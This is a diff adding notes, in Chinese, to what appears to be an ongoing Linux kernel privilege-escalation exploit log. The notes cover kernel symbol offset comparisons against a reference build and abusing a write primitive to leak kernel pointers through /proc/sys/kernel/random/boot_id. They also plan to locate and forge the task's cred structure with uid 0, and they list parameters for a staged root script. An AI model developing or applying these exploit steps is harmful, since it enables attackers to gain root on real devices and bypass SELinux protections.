@@ -3497,3 +3497,41 @@ Step3 用读拿到 init_user_ns / 当前 cred 的真实地址（可读即证明 
 Step4 假 cred（复制真实 cred 的 user/group_info/security 指针，只把 uid/euid/fsuid 改 0）
        + 指针写 *(task->cred)=fake ⇒ getuid()==0
 ```
+
+## A242（round 1056）：读通道的可行性 + 附带写代价 + 一键脚本
+
+### ★ 我们与参考 build 的差异定位（重要）
+```
+                    我们(off)      参考(off)      差
+loggers             0x2ba5dc8      0x2ba5dc8      0     ✓ 一致
+nfulnl_logger       0x2ba5ea0      0x2ba5ea0      0     ✓ 一致
+random_table        0x2c4d890      0x2c4d890      0     ✓ 一致
+selinux_enforcing   0x2465200      0x2456200   +0xF000  ✗ 相差 0xF000
+empty_zero_page     0x2462000      0x2453000   +0xF000  ✗ 相差 0xF000
+⇒ **两者 .data 段完全一致，rodata 段相差 0xF000**（不同 .config/不同代码量导致 rodata 变大）
+⇒ 结论：参考的 **.data/结构体偏移可直接用**；**rodata 符号（selinux_enforcing 等）必须用我们自己的 syms**
+```
+
+### 读通道 `random_table[boot_id].data` 的地址与值（本机）
+```
+写入地址 = g_text + (0x2c4d998 - 8) = g_text + 0x2c4d990     (parent+8 落点)
+写入值   = g_text + 0x2ba5dc8        (= &loggers[0][0]，.data 可写 ⇒ 附带写安全)
+⇒ 之后 `cat /proc/sys/kernel/random/boot_id` 会从 loggers 取 16B 当 UUID 打印
+   · 附带写 (b) 会把 pc 写进 *(loggers) 前 8B ⇒ boot_id 第 1 个 8B 变成我们的 pc（可控）
+   · loggers+8 的 8B 仍是原值 ⇒ 仍能泄漏一个内核指针
+```
+
+### A243 每个"非零值写入"的固定代价（必须记住）
+```
+形状(a) 附带写 (b)：*(value) = pc     —— value 是我们写的值
+⇒ 想读某地址 X（把 .data 指向 X），就会同时把 pc 写到 X 的前 8B
+⇒ 只能读"前 8B 被写坏也无所谓"的位置（如 scratch、loggers、或 task_struct 里次要字段）
+⇒ **CLEAN1 一旦通过，就能在同一 boot 内做多次写**（每次独立进程、各自栈镜像）
+   ⇒ 用滑动窗口逐段读 task_struct，找到 cred 指针（每段只需 1 次写）
+```
+
+### 一键脚本（已入库 tmp/root/step12.sh）
+```
+Step1  G12_CLEAN1=1 G12_R1ONLY=1 G12_R1_PC_SB=0x2ff8 G12_R1_RIGHT=0 + WALK_SCHED ⇒ 期望设备存活
+Step2  G12_CLEAN1=1 G12_R1_PC_REL=0x2c4d990 G12_R1_RIGHT_REL=0x2ba5dc8 ⇒ 期望 boot_id 内容变化
+```
